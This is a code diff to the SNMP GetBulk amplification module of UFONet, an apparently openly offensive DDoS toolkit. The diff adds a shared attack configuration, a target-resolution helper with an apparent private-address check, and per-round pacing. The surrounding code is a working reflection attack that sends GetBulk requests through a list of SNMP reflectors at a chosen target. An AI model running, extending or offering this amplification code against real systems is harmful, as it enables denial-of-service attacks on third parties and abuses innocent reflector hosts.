@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 import sys, random, socket
 try:
     from scapy.all import *
@@ -42,7 +43,8 @@ def _getbulk_payload():
             varbind)
     return body
 
-def getbulkize(target, rounds):
+def getbulkize(target, rounds, cfg=None):
+    cfg = cfg if cfg is not None else AttackConfig()
     port = 161
     if target.startswith('http://'):
         target = target.replace('http://', '')
@@ -54,24 +56,17 @@ def getbulkize(target, rounds):
             target = host_part
             port = int(port_part)
     try:
-        ip = socket.gethostbyname(target)
-    except (OSError, socket.error):
-        try:
-            import dns.resolver
-            from core._dns_pool import random_resolvers
-            r = dns.resolver.Resolver()
-            r.nameservers = random_resolvers(2)
-            for a in r.resolve(target, "A"):
-                ip = str(a)
-                break
-        except Exception:
-            ip = target
+        ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+    except AttackError as _gate:
+        print("[Error] [AI] [GETBULK] " + str(_gate))
+        return
     n = 0
     try:
         with open(snmp_file) as f:
             snmp_d = f.read().splitlines()
         f.close()
         for x in range(0, int(rounds)):
+            cfg.pace()
             try:
                 n = n + 1
                 print("[Info] [AI] [GETBULK] Shooting 'magnetar' ["+str(n)+"] -> [REFLECTING!]")
@@ -90,6 +85,7 @@ def getbulkize(target, rounds):
         print("[Error] [AI] [GETBULK] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class GETBULK(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] SNMP GetBulk Amplification (GETBULK) is ready to fire: [" , rounds, "shots ]")
-        getbulkize(target, rounds)
+        getbulkize(target, rounds, cfg)
